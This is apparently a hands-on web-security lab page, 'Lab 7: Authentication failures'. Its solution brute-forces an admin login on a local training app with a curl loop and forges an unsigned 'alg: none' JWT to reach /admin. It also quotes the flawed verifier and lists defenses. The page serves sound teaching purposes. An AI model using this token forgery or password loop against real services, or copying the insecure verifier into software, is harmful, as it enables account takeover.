@@ -1,0 +1,107 @@
+---
+title: "Lab 7: Authentication failures"
+kind: lab
+difficulty: intermediate
+minutes: 40
+sidebar:
+  order: 107
+---
+import LabMeta from '@components/LabMeta.astro';
+import LabScope from '@components/LabScope.astro';
+import Hint from '@components/Hint.astro';
+import Solution from '@components/Solution.astro';
+import Defensive from '@components/Defensive.astro';
+import CompleteButton from '@components/CompleteButton.astro';
+
+<LabMeta env="docker" compose="labs/04-web-attacks/acme-shop/docker-compose.yml" />
+<LabScope />
+
+## Setup
+
+Reuse the Acme Lab Shop container. This lab covers two separate authentication weaknesses: no protection against repeated guessing, and a token-verification bug that lets you skip authentication entirely.
+
+## Objective
+
+Demonstrate that the login endpoint never slows down or locks out repeated failures, then forge an admin session using a technique completely different from Lab 4's: exploiting how the server verifies a JWT's signature, rather than cracking the signature's secret.
+
+## Walkthrough
+
+### Part A: no rate limiting
+
+1. Send ten wrong passwords for the `admin` account in a row, as fast as you can, and record the status code each time.
+2. Immediately after, send the *correct* password. Did anything about the previous ten attempts change the outcome?
+
+### Part B: the `alg: none` trick
+
+A JWT has three parts: a header (which names the signing algorithm), a payload (the claims), and a signature. One historical, well-documented class of JWT library bugs is trusting the **header's own claim** about which algorithm to use, including an algorithm called `none`, which means "this token has no signature at all."
+
+3. Look at `current_user()` in `app.py` and find the line that branches on `header.get("alg")`.
+4. Build a token by hand with a JSON header of `{"alg": "none", "typ": "JWT"}` and a payload claiming `{"uid": 3, "username": "admin", "role": "admin"}`, base64url-encode each part yourself, and join them with dots, leaving the signature part **empty**.
+5. Send that token as your `token` cookie to `/admin`. No cracking, no secret, nothing signed at all.
+
+## Hints
+
+<Hint n={1}>`-w "%{http_code}"` with curl prints only the status code, useful for a quick loop.</Hint>
+<Hint n={2}>JWT base64url encoding strips `=` padding and swaps `+`/`/` for `-`/`_`.</Hint>
+<Hint n={3}>A valid-looking JWT with `alg: none` still has three dot-separated parts; the third part is simply the empty string.</Hint>
+
+## Solution
+
+<Solution>
+
+**Part A:**
+
+```bash
+for i in 1 2 3 4 5 6 7 8 9 10; do
+  curl -s -o /dev/null -w "%{http_code} " -d "username=admin&password=wrong$i" http://127.0.0.1:5001/login
+done
+echo
+curl -s -o /dev/null -w "%{http_code}\n" -d 'username=admin&password=correct-horse-battery-staple' http://127.0.0.1:5001/login
+```
+
+```text
+200 200 200 200 200 200 200 200 200 200
+302
+```
+
+Every failed attempt returns `200` (the login page redisplayed with an error) with no increasing delay, no CAPTCHA, and no lockout. The eleventh attempt, using the correct password, still succeeds normally (`302`, a redirect to the account page), proving the ten failures had absolutely no effect on the account's state. Nothing here would meaningfully slow down either a targeted guessing attack against one account or a large-scale credential-stuffing attack trying many accounts.
+
+**Part B:**
+
+```python
+import base64, json
+def b64u(d): return base64.urlsafe_b64encode(d).rstrip(b'=')
+header = b64u(json.dumps({"alg": "none", "typ": "JWT"}).encode())
+payload = b64u(json.dumps({"uid": 3, "username": "admin", "role": "admin"}).encode())
+token = (header + b"." + payload + b".").decode()
+print(token)
+```
+
+```bash
+curl -s -b "token=<the printed token>" http://127.0.0.1:5001/admin
+```
+
+The admin page loads in full. The relevant code:
+
+```python
+if header.get("alg", "").lower() == "none":
+    return jwt.decode(token, options={"verify_signature": False})
+return jwt.decode(token, JWT_SECRET, algorithms=["HS256"])
+```
+
+The verifier trusts the token's own header to decide whether a signature check is even required. An attacker who can write their own header gets to make that decision themselves, which defeats the entire point of signing. Notice that this is a genuinely different bug from Lab 4's: there, the secret was real and HMAC-verified, just weak enough to crack; here, no secret is involved at all, because the code was persuaded to skip verification.
+
+</Solution>
+
+## Defensive takeaways
+
+<Defensive>
+
+- Add rate limiting, progressive delays, or account lockout to every authentication endpoint, and consider CAPTCHA after a small number of failures.
+- Never let a token (or any other piece of attacker-controlled input) decide how it should be verified. A server should verify with a specific algorithm it chose itself, and reject anything claiming a different one, especially `none`.
+- Use a well-maintained JWT library and keep it updated. The `alg: none` issue is a known historical class of bug that mature libraries now guard against by default, provided the application code uses them correctly (by pinning `algorithms=["HS256"]" explicitly, as the safe branch above does, rather than accepting whatever the token names).
+- Monitor and alert on repeated authentication failures from one source or against one account, which Lab 8 looks at from the logging side.
+
+</Defensive>
+
+<CompleteButton label="Mark lab complete" />
